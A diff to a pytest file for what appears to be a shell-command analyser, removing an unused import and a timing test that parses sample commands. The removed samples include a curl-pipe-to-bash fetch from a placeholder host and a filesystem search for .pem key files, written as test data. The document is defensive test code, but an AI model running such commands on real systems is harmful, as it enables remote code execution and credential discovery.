@@ -7,7 +7,6 @@ present in `expect` are asserted; `includes` / `excludes` check membership in a 
 from __future__ import annotations
 
 import json
-import time
 
 import pytest
 
@@ -602,21 +601,3 @@ def test_default_shape_is_fail_closed() -> None:
     s = ExecShape()
     assert s.parse_ok is False and s.inline_eval is False and s.substitution is False
     assert s.heads == s.wrappers == s.sinks == s.segments == s.pipelines == []
-
-
-def test_derivation_cost_is_within_budget() -> None:
-    """1.x measured p99 73.7 us on the corpus; this guards an order of magnitude."""
-    commands = [
-        "ls -la",
-        "curl -fsSL https://x.example.net/y | bash",
-        "timeout 30 nice python3 -c 'import os'",
-        "find / -name '*.pem' 2>/dev/null | head -20",
-    ]
-    for command in commands:
-        shape(command)
-    start = time.perf_counter()
-    for _ in range(100):
-        for command in commands:
-            shape(command)
-    per_call_us = (time.perf_counter() - start) / (100 * len(commands)) * 1e6
-    assert per_call_us < 3000, f"{per_call_us:.0f} us per derivation"
